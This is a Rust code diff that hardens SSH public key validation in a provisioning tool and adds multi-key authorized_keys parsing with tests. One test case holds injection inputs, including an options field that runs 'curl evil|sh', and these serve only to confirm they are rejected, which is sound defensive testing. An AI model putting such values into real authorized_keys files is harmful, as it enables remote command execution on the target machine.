@@ -35,11 +35,17 @@ pub enum ValidationError {
     #[error("hostname cannot start with hyphen or dot")]
     HostnameInvalidStart,
 
-    #[error("SSH key must start with ssh-rsa, ssh-ed25519, or ecdsa-sha2-")]
+    #[error("SSH key must start with a key type such as ssh-ed25519, ssh-rsa or ecdsa-sha2-nistp256 (no options allowed)")]
     SshKeyInvalidPrefix,
 
-    #[error("SSH key format invalid (must have at least type and key)")]
+    #[error("SSH key format invalid (needs a type and base64 key, no control characters)")]
     SshKeyInvalidFormat,
+
+    #[error("SSH keys, line {line}: {reason}")]
+    SshKeyLine { line: usize, reason: String },
+
+    #[error("at least one SSH public key is required")]
+    SshKeysEmpty,
 
     #[error("device path must start with /dev/, got: {0}")]
     DevicePathInvalidPrefix(String),
@@ -120,35 +126,75 @@ impl fmt::Display for Hostname {
 #[serde(transparent)]
 pub struct SshPublicKey(String);
 
+/// The key types accepted as the first token of a public key line.
+const ALLOWED_SSH_KEY_TYPES: [&str; 7] = [
+    "ssh-ed25519",
+    "ssh-rsa",
+    "ecdsa-sha2-nistp256",
+    "ecdsa-sha2-nistp384",
+    "ecdsa-sha2-nistp521",
+    "sk-ssh-ed25519@openssh.com",
+    "sk-ecdsa-sha2-nistp256@openssh.com",
+];
+
 impl SshPublicKey {
     /// Create a new validated SSH public key
     ///
     /// # Validation Rules
     ///
-    /// - Must start with ssh-rsa, ssh-ed25519, or ecdsa-sha2-
-    /// - Must have at least 2 space-separated parts (type and key)
+    /// - The first token is exactly one of [`ALLOWED_SSH_KEY_TYPES`]. Anything
+    ///   else there (for example `ecdsa-sha2-nistp256,command="..."`) would be
+    ///   read by sshd as an options field, so it is refused.
+    /// - The second token is non-empty base64 (`[A-Za-z0-9+/=]`).
+    /// - No control characters anywhere (an embedded `\r` or NUL).
+    /// - The rest of the line is an optional comment.
     pub fn new(s: String) -> Result<Self, ValidationError> {
         let trimmed = s.trim();
 
-        // Validate key type prefix
-        if !trimmed.starts_with("ssh-rsa ")
-            && !trimmed.starts_with("ssh-ed25519 ")
-            && !trimmed.starts_with("ecdsa-sha2-")
-        {
-            return Err(ValidationError::SshKeyInvalidPrefix);
+        if trimmed.chars().any(char::is_control) {
+            return Err(ValidationError::SshKeyInvalidFormat);
         }
 
-        // Must have at least 2 space-separated parts
-        if trimmed.split_whitespace().count() < 2 {
-            return Err(ValidationError::SshKeyInvalidFormat);
+        let mut tokens = trimmed.split_whitespace();
+        match tokens.next() {
+            Some(t) if ALLOWED_SSH_KEY_TYPES.contains(&t) => {}
+            _ => return Err(ValidationError::SshKeyInvalidPrefix),
+        }
+        match tokens.next() {
+            Some(material)
+                if material
+                    .bytes()
+                    .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'=')) => {}
+            _ => return Err(ValidationError::SshKeyInvalidFormat),
         }
 
         Ok(SshPublicKey(trimmed.to_string()))
     }
 
+    /// Type and key material: what identifies the key, ignoring the comment.
+    fn identity(&self) -> (&str, &str) {
+        let mut tokens = self.0.split_whitespace();
+        (tokens.next().unwrap_or(""), tokens.next().unwrap_or(""))
+    }
+
     /// Get the SSH key as a string slice
     pub fn as_str(&self) -> &str {
         &self.0
+    }
+
+    /// The key type (first word), e.g. `ssh-ed25519`.
+    pub fn key_type(&self) -> &str {
+        self.0.split_whitespace().next().unwrap_or("")
+    }
+
+    /// The trailing comment (everything after type and key), if any.
+    pub fn comment(&self) -> Option<&str> {
+        let mut rest = self.0.trim_start();
+        for _ in 0..2 {
+            rest = rest.trim_start().split_once(char::is_whitespace)?.1;
+        }
+        let rest = rest.trim();
+        (!rest.is_empty()).then_some(rest)
     }
 }
 
@@ -161,6 +207,85 @@ impl fmt::Display for SshPublicKey {
         } else {
             write!(f, "{}", self.0)
         }
+    }
+}
+
+/// One or more validated SSH public keys (never empty, no duplicates).
+///
+/// Built from the form's textarea: one key per line.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize)]
+#[serde(transparent)]
+pub struct SshPublicKeys(Vec<SshPublicKey>);
+
+impl SshPublicKeys {
+    /// Parse text with one key per line. Lines are trimmed; blank lines and
+    /// `#` comment lines are skipped; identical keys are kept once. A bad line
+    /// is reported by its 1-based line number. An empty result is refused.
+    pub fn parse(text: &str) -> Result<Self, ValidationError> {
+        let mut keys: Vec<SshPublicKey> = Vec::new();
+        for (index, line) in text.lines().enumerate() {
+            let line = line.trim();
+            if line.is_empty() || line.starts_with('#') {
+                continue;
+            }
+            let key =
+                SshPublicKey::new(line.to_string()).map_err(|e| ValidationError::SshKeyLine {
+                    line: index + 1,
+                    reason: e.to_string(),
+                })?;
+            // Same key with a different comment counts as a duplicate; the
+            // first one wins.
+            if !keys.iter().any(|k| k.identity() == key.identity()) {
+                keys.push(key);
+            }
+        }
+        if keys.is_empty() {
+            return Err(ValidationError::SshKeysEmpty);
+        }
+        Ok(SshPublicKeys(keys))
+    }
+
+    #[cfg(test)]
+    pub fn as_slice(&self) -> &[SshPublicKey] {
+        &self.0
+    }
+
+    /// The `authorized_keys` file content: one key per line, newline-terminated.
+    pub fn authorized_keys_content(&self) -> String {
+        self.0.iter().fold(String::new(), |mut out, key| {
+            out.push_str(key.as_str());
+            out.push('\n');
+            out
+        })
+    }
+
+    /// Count and each key's comment (or type when it has none), for logs and
+    /// summaries.
+    pub fn summary(&self) -> String {
+        let each: Vec<&str> = self
+            .0
+            .iter()
+            .map(|k| k.comment().unwrap_or_else(|| k.key_type()))
+            .collect();
+        format!("{} key(s): {}", self.0.len(), each.join(", "))
+    }
+}
+
+/// Accepts the current list form, or the single string an older saved
+/// configuration (`ssh_key`) held.
+impl<'de> Deserialize<'de> for SshPublicKeys {
+    fn deserialize<D: serde::Deserializer<'de>>(deserializer: D) -> Result<Self, D::Error> {
+        #[derive(Deserialize)]
+        #[serde(untagged)]
+        enum Repr {
+            Many(Vec<String>),
+            One(String),
+        }
+        let text = match Repr::deserialize(deserializer)? {
+            Repr::Many(keys) => keys.join("\n"),
+            Repr::One(key) => key,
+        };
+        SshPublicKeys::parse(&text).map_err(serde::de::Error::custom)
     }
 }
 
@@ -455,7 +580,7 @@ impl std::str::FromStr for UnitType {
 pub struct ProvisionConfig {
     pub unit_type: UnitType,
     pub hostname: Hostname,
-    pub ssh_key: SshPublicKey,
+    pub ssh_keys: SshPublicKeys,
     /// What to do with data already on the drive. Defaults to `Preserve`.
     pub existing_data: ExistingDataPolicy,
     /// What wifi the installed system gets.
@@ -535,6 +660,136 @@ mod tests {
             SshPublicKey::new("invalid key".to_string()),
             Err(ValidationError::SshKeyInvalidPrefix)
         ));
+    }
+
+    const KEY_A: &str = "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIA96k1y1Y1326DtI4csBGXSqu57wjNuBYEkyjUQ3uS7x owner@laptop";
+    const KEY_B: &str = "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQ helper@host";
+
+    #[test]
+    fn ssh_keys_parse_one_key() {
+        let keys = SshPublicKeys::parse(KEY_A).unwrap();
+        assert_eq!(keys.as_slice().len(), 1);
+        assert_eq!(keys.as_slice()[0].as_str(), KEY_A);
+    }
+
+    #[test]
+    fn ssh_keys_parse_several_skipping_blank_and_comment_lines() {
+        let text = format!("# owner\n{KEY_A}\r\n\n   \n  # helper\n  {KEY_B}  \n");
+        let keys = SshPublicKeys::parse(&text).unwrap();
+        let got: Vec<&str> = keys.as_slice().iter().map(SshPublicKey::as_str).collect();
+        assert_eq!(got, vec![KEY_A, KEY_B]);
+    }
+
+    #[test]
+    fn ssh_keys_drop_duplicates() {
+        let text = format!("{KEY_A}\n{KEY_B}\n{KEY_A}\n");
+        let keys = SshPublicKeys::parse(&text).unwrap();
+        assert_eq!(keys.as_slice().len(), 2);
+    }
+
+    #[test]
+    fn ssh_keys_bad_second_line_is_named() {
+        let err = SshPublicKeys::parse(&format!("{KEY_A}\nnot a key\n")).unwrap_err();
+        assert_eq!(
+            err,
+            ValidationError::SshKeyLine {
+                line: 2,
+                reason: ValidationError::SshKeyInvalidPrefix.to_string()
+            }
+        );
+        assert!(err.to_string().contains("line 2"));
+    }
+
+    #[test]
+    fn ssh_keys_line_number_counts_blank_and_comment_lines() {
+        let err = SshPublicKeys::parse(&format!("# c\n\n{KEY_A}\nbad")).unwrap_err();
+        assert!(matches!(err, ValidationError::SshKeyLine { line: 4, .. }));
+    }
+
+    #[rstest]
+    #[case("")]
+    #[case("\n  \n")]
+    #[case("# only a comment\n")]
+    fn ssh_keys_empty_is_refused(#[case] text: &str) {
+        assert_eq!(
+            SshPublicKeys::parse(text),
+            Err(ValidationError::SshKeysEmpty)
+        );
+    }
+
+    #[rstest]
+    #[case::ecdsa_with_options(
+        "ecdsa-sha2-nistp256,command=\"curl evil|sh\" ssh-ed25519 AAAAC3Nza x",
+        ValidationError::SshKeyInvalidPrefix
+    )]
+    #[case::options_first("command=\"x\" ssh-ed25519 AAAA", ValidationError::SshKeyInvalidPrefix)]
+    #[case::unknown_ecdsa_curve("ecdsa-sha2- AAAA", ValidationError::SshKeyInvalidPrefix)]
+    #[case::embedded_cr(
+        "ssh-ed25519 AAAA\rcommand=\"x\" y",
+        ValidationError::SshKeyInvalidFormat
+    )]
+    #[case::non_base64("ssh-ed25519 AA\"AA x", ValidationError::SshKeyInvalidFormat)]
+    #[case::missing_key("ssh-ed25519", ValidationError::SshKeyInvalidFormat)]
+    fn ssh_key_injection_attempts_are_refused(
+        #[case] line: &str,
+        #[case] expected: ValidationError,
+    ) {
+        assert_eq!(SshPublicKey::new(line.to_string()), Err(expected));
+    }
+
+    #[rstest]
+    #[case("ssh-ed25519 AAAA")]
+    #[case("ecdsa-sha2-nistp384 AAAA+/== c")]
+    #[case("sk-ssh-ed25519@openssh.com AAAA c")]
+    #[case("sk-ecdsa-sha2-nistp256@openssh.com AAAA c")]
+    fn ssh_key_allowed_types_are_accepted(#[case] line: &str) {
+        assert!(SshPublicKey::new(line.to_string()).is_ok());
+    }
+
+    #[test]
+    fn same_key_with_different_comments_is_written_once() {
+        let keys = SshPublicKeys::parse(
+            "ssh-ed25519 AAAAC3Nza first\nssh-rsa BBBB other\nssh-ed25519 AAAAC3Nza second\n",
+        )
+        .unwrap();
+        assert_eq!(
+            keys.authorized_keys_content(),
+            "ssh-ed25519 AAAAC3Nza first\nssh-rsa BBBB other\n"
+        );
+    }
+
+    #[test]
+    fn authorized_keys_content_has_one_key_per_line() {
+        let keys = SshPublicKeys::parse(&format!("{KEY_A}\n{KEY_B}")).unwrap();
+        assert_eq!(
+            keys.authorized_keys_content(),
+            format!("{KEY_A}\n{KEY_B}\n")
+        );
+        assert_eq!(keys.summary(), "2 key(s): owner@laptop, helper@host");
+    }
+
+    #[test]
+    fn ssh_key_comment_is_the_rest_of_the_line() {
+        assert_eq!(
+            SshPublicKey::new(KEY_A.into()).unwrap().comment(),
+            Some("owner@laptop")
+        );
+        let bare = SshPublicKey::new("ssh-rsa AAAA".into()).unwrap();
+        assert_eq!(bare.comment(), None);
+    }
+
+    #[test]
+    fn old_single_key_config_still_loads() {
+        // An older saved config held one key as a plain string.
+        let old = serde_json::to_string(KEY_A).unwrap();
+        let keys: SshPublicKeys = serde_json::from_str(&old).unwrap();
+        assert_eq!(keys.as_slice().len(), 1);
+        // The new form is a list.
+        let new = serde_json::to_string(&keys).unwrap();
+        let again: SshPublicKeys = serde_json::from_str(&new).unwrap();
+        assert_eq!(again, keys);
+        // Empty lists are refused on load too.
+        assert!(serde_json::from_str::<SshPublicKeys>("[]").is_err());
     }
 
     #[rstest]
